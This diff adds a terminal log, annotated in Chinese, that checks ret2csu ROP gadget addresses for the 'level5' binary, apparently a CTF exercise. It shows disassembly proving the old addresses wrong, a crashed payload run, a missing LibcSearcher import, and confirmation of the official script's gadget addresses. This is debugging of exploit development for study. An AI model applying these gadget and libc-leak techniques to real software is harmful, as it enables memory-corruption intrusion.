@@ -1,0 +1,78 @@
+$ bash tools/probe_old_addresses.sh
+===== 1) 旧脚本中的地址在真实二进制里是什么 =====
+[旧报告声称] csu_gadget_1 = 0x4005F0 : mov rdx,r15 / mov rsi,r14 / mov edi,r13d / call [r12+rbx*8]
+[旧报告声称] csu_gadget_2 = 0x400606 : mov rbx,[rsp+8] ... add rsp,0x38 / ret
+
+--- 真实二进制 0x4005f0 起按指令边界反汇编（注意 0x4005f0 落在 call _init 的指令中间）---
+
+level5:     file format elf64-x86-64
+
+
+Disassembly of section .text:
+
+00000000004005ec <__libc_csu_init+0x2c>:
+  4005ec:	e8 0f fe ff ff       	call   400400 <_init>
+  4005f1:	48 85 ed             	test   rbp,rbp
+  4005f4:	74 20                	je     400616 <__libc_csu_init+0x56>
+  4005f6:	31 db                	xor    ebx,ebx
+  4005f8:	0f 1f 84 00 00 00 00 	nop    DWORD PTR [rax+rax*1+0x0]
+  4005ff:	00 
+--- 真实二进制 0x4005f0 起的字节 ---
+
+level5:     file format elf64-x86-64
+
+Contents of section .text:
+ 4005f0 ff4885ed 742031db 0f1f8400 00000000  .H..t 1.........
+--- 真实二进制 0x4005f0 当作入口反汇编 ---
+
+level5:     file format elf64-x86-64
+
+
+Disassembly of section .text:
+
+00000000004005f0 <__libc_csu_init+0x30>:
+  4005f0:	ff 48 85             	dec    DWORD PTR [rax-0x7b]
+  4005f3:	ed                   	in     eax,dx
+  4005f4:	74 20                	je     400616 <__libc_csu_init+0x56>
+  4005f6:	31 db                	xor    ebx,ebx
+  4005f8:	0f 1f 84 00 00 00 00 	nop    DWORD PTR [rax+rax*1+0x0]
+  4005ff:	00 
+  400600:	4c 89              	mov    rdx,r13
+
+--- 真实二进制 0x400606 处的指令（是 mov edi,r15d，不是恢复寄存器的 gadget）---
+
+level5:     file format elf64-x86-64
+
+
+Disassembly of section .text:
+
+0000000000400600 <__libc_csu_init+0x40>:
+  400600:	4c 89 ea             	mov    rdx,r13
+  400603:	4c 89 f6             	mov    rsi,r14
+  400606:	44 89 ff             	mov    edi,r15d
+  400609:	41 ff 14 dc          	call   QWORD PTR [r12+rbx*8]
+
+===== 2) 用旧脚本的地址发第一阶段 payload，观察结果 =====
+[*] payload 长度 = 0x110, 旧地址 = 0x400606 / 0x4005f0
+[x] Starting local process './level5'
+[+] Starting local process './level5': pid 5593
+[*] 期望泄露 8 字节 write 地址, 实际收到: b''
+[*] 进程退出状态: None  (负数表示被信号杀死: -11 = SIGSEGV)
+[*] Stopped process './level5' (pid 5593)
+[结论] 旧脚本的 0x4005F0/0x400606 不适用于官方 level5 二进制 -> 崩溃, 无泄露
+
+===== 3) 旧脚本本身能否直接运行（依赖 LibcSearcher） =====
+Traceback (most recent call last):
+  File "/tmp/Ex2B_src_copy.py", line 2, in <module>
+    from LibcSearcher import *
+ModuleNotFoundError: No module named 'LibcSearcher'
+[旧脚本运行退出码: 1]
+
+===== 4) 官方脚本(level5.py)的地址与真实二进制一致性 =====
+[官方脚本] csu_front_addr=0x400600, csu_end_addr=0x40061A
+0000000000400600 <__libc_csu_init+0x40>:
+  400600:	4c 89 ea             	mov    rdx,r13
+  400609:	41 ff 14 dc          	call   QWORD PTR [r12+rbx*8]
+000000000040061a <__libc_csu_init+0x5a>:
+  40061a:	5b                   	pop    rbx
+[结论] 官方脚本两个地址与真实二进制完全一致
